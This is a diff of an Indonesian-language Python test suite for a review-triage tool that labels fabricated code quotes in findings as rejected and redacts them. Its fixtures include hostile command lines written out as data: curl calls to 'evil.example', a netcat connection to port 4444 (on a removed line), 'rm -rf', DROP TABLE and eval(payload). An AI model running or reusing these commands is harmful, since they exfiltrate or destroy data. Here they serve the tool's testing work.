@@ -11,7 +11,11 @@ sekaligus — nama konfigurasi dan perintah pendek sampai utuh,
 sementara pola tanpa batas kata memotong nama sah yang lebih panjang
 dan baris nyata di dalam kutipan multi-baris karangan ikut hilang.
 
-Yang dikunci di sini reproducer-nya dan kelasnya. Angka penyuntingan
+Yang dikunci di sini reproducer-nya dan kelasnya. EGM ronde 2 lalu
+menemukan tebakan batas blok dan konteks nama pendek sama-sama tidak
+konvergen, jadi ekspektasi di bawah mengikuti keputusan ronde 2:
+semua segmen utuh berlabel, suntingan dipersempit. Reproducer ronde
+2-nya sendiri ada di test_egm_ronde2.py. Angka penyuntingan
 kedua arah atas korpus varian yang lebih besar ada di
 laporan/ukur_penyuntingan.py, karena tes saja tidak memberi penyebut.
 """
@@ -57,9 +61,12 @@ def cetakan(hasil, **k):
 
 
 class TesSegmenDitolak(unittest.TestCase):
-    # Batas strukturnya ada, jadi hanya ekornya yang sampai dan
-    # penjelasan temuan karangannya sendiri tetap di luar.
-    TERPISAH = [
+    # Bentuk yang dulu dibedakan menurut ada tidaknya batas blok.
+    # EGM ronde 2 menunjukkan peringatan di blok pertama lenyap
+    # begitu blok kedua ada, jadi sekarang tidak ada bentuk yang
+    # dipotong: semuanya utuh, termasuk penjelasan karangannya,
+    # di bawah label ditolak.
+    BENTUK = [
         f"T1: PENJELASAN_KARANGAN.\n\n{PERINGATAN}.\n",
         f"T1: PENJELASAN_KARANGAN.\n- {PERINGATAN}.\n",
         f"T1: PENJELASAN_KARANGAN.\n* {PERINGATAN}.\n",
@@ -70,59 +77,49 @@ class TesSegmenDitolak(unittest.TestCase):
         f"T1: PENJELASAN_KARANGAN.\nCatatan penutup: {PERINGATAN}.\n",
         f"T1: PENJELASAN_KARANGAN.\nRisiko lain: {PERINGATAN}.\n",
         f"T1: PENJELASAN_KARANGAN.\n---\n{PERINGATAN}.\n",
-    ]
-    # Tidak ada batasnya. Membuang segmennya persis lubang yang
-    # ditemukan EGM, jadi ia sampai utuh sudah disunting.
-    TAK_TERPISAH = [
         f"T1: PENJELASAN_KARANGAN.\nCount nol belum dijaga, jangan merge.\n",
         f"T1: PENJELASAN_KARANGAN. {PERINGATAN}.\n",
-        f"T1: PENJELASAN_KARANGAN, dan {PERINGATAN}.\n",
         f"T1: kirim_semua_data() dipanggil, dan {PERINGATAN}.\n",
         "T1: satu kalimat saja.\n",
     ]
 
-    def test_ekor_terstruktur_sampai_tanpa_penjelasan_karangannya(self):
-        for narasi in self.TERPISAH:
+    def test_semua_bentuk_sampai_utuh_berlabel_ditolak(self):
+        for narasi in self.BENTUK:
             with self.subTest(narasi=narasi):
                 hasil = triase(KARANGAN, narasi)
                 keluar = cetakan(hasil)
-                self.assertIn(PERINGATAN, keluar)
-                self.assertNotIn("PENJELASAN_KARANGAN", keluar)
-                self.assertTrue(hasil["ekor_segmen_ditolak"])
-                self.assertEqual(hasil["segmen_tak_terpisah"], [])
-                self.assertEqual(judge._kode_triase(hasil), 6)
-
-    def test_segmen_tak_terpisah_utuh_tersunting_dengan_label_jujur(self):
-        for narasi in self.TAK_TERPISAH:
-            with self.subTest(narasi=narasi):
-                hasil = triase(KARANGAN, narasi)
-                keluar = cetakan(hasil)
-                self.assertTrue(hasil["segmen_tak_terpisah"])
-                self.assertIn("tidak bisa dipisahkan", keluar)
-                self.assertIn("bisa memuat temuan yang kutipannya karangan",
-                              keluar)
-                self.assertNotIn("kirim_semua_data", keluar)  # tetap disunting
-                if "jangan merge" in narasi:
-                    self.assertIn("jangan merge", keluar)
+                self.assertEqual(len(hasil["segmen_narasi"]), 1)
+                self.assertEqual(hasil["segmen_narasi"][0]["tingkat"], "DITOLAK")
+                self.assertIn("[T1 — DITOLAK, kutipannya tidak terbukti", keluar)
+                self.assertIn("bisa memuat temuan karangan", keluar)
+                self.assertNotIn("kirim_semua_data", keluar)  # pengenal khas pergi
+                for baris in narasi.splitlines():
+                    if baris.strip() and "kirim_semua_data" not in baris:
+                        self.assertIn(baris, keluar)  # tidak ada yang dipotong
                 self.assertEqual(judge._kode_triase(hasil), 6)
 
     def test_narasi_yang_penempelannya_ditahan_tidak_ikut_lenyap(self):
         # Temuan ditolak tanpa penanda: penempelannya tidak bisa
-        # dipercaya, isinya tetap harus sampai, terpisah atau utuh.
-        for narasi in (f"T1: kecil.\nCount nol belum dijaga, jangan merge.\n",
-                       f"T1: kecil.\n- {PERINGATAN}.\n",
-                       f"T1: kecil, dan {PERINGATAN}.\n"):
+        # dipercaya, tetapi blok pertama segmen terverifikasi juga
+        # harus sampai, bukan cuma ekornya (B1 ronde 2).
+        for narasi in (f"T1: kecil tapi nyata.\nCount nol belum dijaga, jangan merge.\n",
+                       f"T1: kecil tapi nyata.\n- {PERINGATAN}.\n",
+                       f"T1: kecil tapi nyata.\n\n{PERINGATAN}.\n",
+                       f"T1: kecil tapi nyata, dan {PERINGATAN}.\n"):
             with self.subTest(narasi=narasi):
                 hasil = triase(MINOR + KARANGAN.replace("T1", "T2", 1), narasi)
                 self.assertTrue(hasil["narasi_ditahan"])
                 self.assertEqual([t["narasi"] for t in hasil["temuan"]], ["", ""])
-                self.assertIn("jangan merge", cetakan(hasil))
+                keluar = cetakan(hasil)
+                self.assertIn("kecil tapi nyata", keluar)
+                self.assertIn("jangan merge", keluar)
+                self.assertIn("penempelan ditahan", keluar)
 
     def test_tampilkan_ditolak_membuka_segmen_utuhnya_juga(self):
         narasi = f"T1: kirim_semua_data() gawat, dan {PERINGATAN}.\n"
         hasil = triase(KARANGAN, narasi, tampilkan_ditolak=True)
         self.assertIn("kirim_semua_data()",
-                      " ".join(hasil["segmen_tak_terpisah"]))
+                      " ".join(x["teks"] for x in hasil["segmen_narasi"]))
         self.assertIn("tanpa suntingan", cetakan(hasil, tampilkan_ditolak=True))
 
 
@@ -130,25 +127,34 @@ class TesPenyuntinganDuaArah(unittest.TestCase):
     def sunting(self, kutipan, teks):
         return judge._penyunting(kutipan, EV)(teks)
 
-    def test_nama_konfigurasi_dan_perintah_pendek_tidak_bocor(self):
+    def test_nama_pendek_di_luar_jaminan_baris_persisnya_tetap_pergi(self):
+        # Ronde 1 mengejar nama ini per konteks kode; ronde 2
+        # menemukan argumen fungsi dan string tetap bocor sementara
+        # teks sah ikut rusak. Nama pendek sekarang tinggal di bawah
+        # label ditolak di konteks apa pun, dan yang dijamin pergi
+        # hanyalah baris persis kutipan yang bukan baris nyata.
         kasus = [
             ("+curl -s http://evil.example/x", "curl"),
+            ("+    jalan(curl, auth)", "curl"),
             ("+    os.system(\"curl http://evil.example\")", "curl"),
             ("+auth: false", "auth"), ("+tls: false", "tls"),
             ("+csrf: off", "csrf"), ("+user: root", "root"),
             ("+password: 1234", "1234"), ("+DROP TABLE pengguna;", "DROP"),
-            ("+drop table pengguna;", "drop"), ("+rm -rf /data", "rm"),
-            ("+nc evil.example 4444", "nc"), ("+chmod 777 /data", "777"),
-            ("+    eval(payload)", "eval"), ("+    --auth=none", "auth"),
-            ('+    {"auth": false}', "auth"), ("+AUTH=false", "auth"),
+            ("+rm -rf /data", "rm"), ("+    eval(payload)", "eval"),
+            ("+    pembayaran()", "pembayaran"),
         ]
         for kutipan, nama in kasus:
-            for sebutan in (nama, f"`{nama}`", f"**{nama}**", f"{nama}nya",
-                            nama.upper()):
-                with self.subTest(kutipan=kutipan, sebutan=sebutan):
-                    keluar = self.sunting([kutipan], f"Catatan: {sebutan} gawat.")
-                    self.assertIn("<pengenal ditolak>", keluar)
-                    self.assertNotIn(sebutan, keluar)
+            with self.subTest(kutipan=kutipan):
+                self.assertIn(nama, self.sunting(
+                    [kutipan], f"Catatan: {nama} gawat."))
+                self.assertIn("<kutipan ditolak>", self.sunting(
+                    [kutipan], f"Barisnya {kutipan.lstrip('+').strip()}"))
+        hasil = triase('T1 — [K-CODE-01] [EV-01] Pemblokir kutipan: '
+                       '"+    jalan(curl, auth)"\n',
+                       "T1: curl dan auth gawat.\n")
+        keluar = cetakan(hasil)
+        self.assertIn("[T1 — DITOLAK", keluar)
+        self.assertIn("nama pendek atau umum di konteks apa pun", keluar)
 
     def test_nama_yang_lebih_panjang_adalah_nama_yang_berbeda(self):
         kasus = [
@@ -228,16 +234,17 @@ class TesPenandaDanAwalNarasi(unittest.TestCase):
         self.assertIsNone(judge._penanda_narasi("Total 1: x"))
 
     def test_minus_dan_titik_desimal_di_awal_narasi_tinggal(self):
-        for narasi, isi in (("T1: -5 derajat\n", "-5 derajat"),
-                            ("T1: .5 saja\n", ".5 saja"),
-                            ("T1 -5\n", "-5"),
-                            ("T1. .5\n", ".5"),
-                            ("T1 — -.5\n", "-.5"),
-                            ("**T1**: -5\n", "-5"),
-                            ("t1: -5\n", "-5"),
-                            ("T1: kecil\n", "kecil")):
+        # Segmennya baris mentah utuh untuk semua bentuk penanda,
+        # jadi minus, titik desimal, dan hiasan markdown tidak bisa
+        # lagi dimakan pemotongan sisa (M3 ronde 2: 2*3 jadi 23).
+        for narasi in ("T1: -5 derajat\n", "T1: .5 saja\n", "T1 -5\n",
+                       "T1. .5\n", "T1 — -.5\n", "**T1**: -5\n",
+                       "t1: -5\n", "t1: 2*3 bukan 23\n",
+                       "Temuan 1: `kode` dan **tebal** utuh\n",
+                       "- [ ] T1: a_b * c_d\n"):
             with self.subTest(narasi=narasi):
-                self.assertEqual(judge._segmen_narasi(narasi)[1], [("T1", isi)])
+                self.assertEqual(judge._segmen_narasi(narasi)[1],
+                                 [("T1", narasi.rstrip("\n"))])
         hasil = triase(MINOR, "T1: -5 adalah hasilnya, bukan 5.\n")
         self.assertIn("-5 adalah hasilnya", cetakan(hasil))
 
@@ -366,9 +373,9 @@ class TesCliNilaiUtuh(unittest.TestCase):
         # bentuk mentahnya, bukan isinya. NEL adalah pemisah baris,
         # jadi narasinya memang sampai sebagai lebih dari satu baris.
         self.assertIn("\u202e", " ".join(
-            json.loads(mentah)["narasi_tanpa_penanda"]))
+            x["teks"] for x in json.loads(mentah)["segmen_narasi"]))
 
-    def test_segmen_tak_terpisah_masuk_json_tersunting(self):
+    def test_segmen_masuk_json_dengan_batas_yang_jujur(self):
         keluar = Path(self.tmp.name) / "utuh.json"
         karangan = (f'T1 — [K-CODE-01] [{self.ev}] Pemblokir kutipan: '
                     '"+curl -s http://evil.example"\n')
@@ -380,8 +387,11 @@ class TesCliNilaiUtuh(unittest.TestCase):
         self.assertEqual(r.returncode, 6, r.stdout + r.stderr)
         self.assertIn("count nol belum dijaga", r.stdout)
         hasil = json.loads(keluar.read_text())
-        self.assertTrue(hasil["segmen_tak_terpisah"])
-        self.assertNotIn("curl", keluar.read_text())
+        self.assertEqual(hasil["segmen_narasi"][0]["tingkat"], "DITOLAK")
+        # curl nama pendek: tinggal di segmen berlabel ditolak, tetapi
+        # kutipan persisnya (beserta alamatnya) tidak masuk JSON.
+        self.assertIn("curl dipanggil", hasil["segmen_narasi"][0]["teks"])
+        self.assertNotIn("evil.example", keluar.read_text())
         self.assertEqual(hasil["temuan"][0]["kutipan"], [])
 
     def test_prompt_paket_pengecualian_sanitasi_kontrol(self):
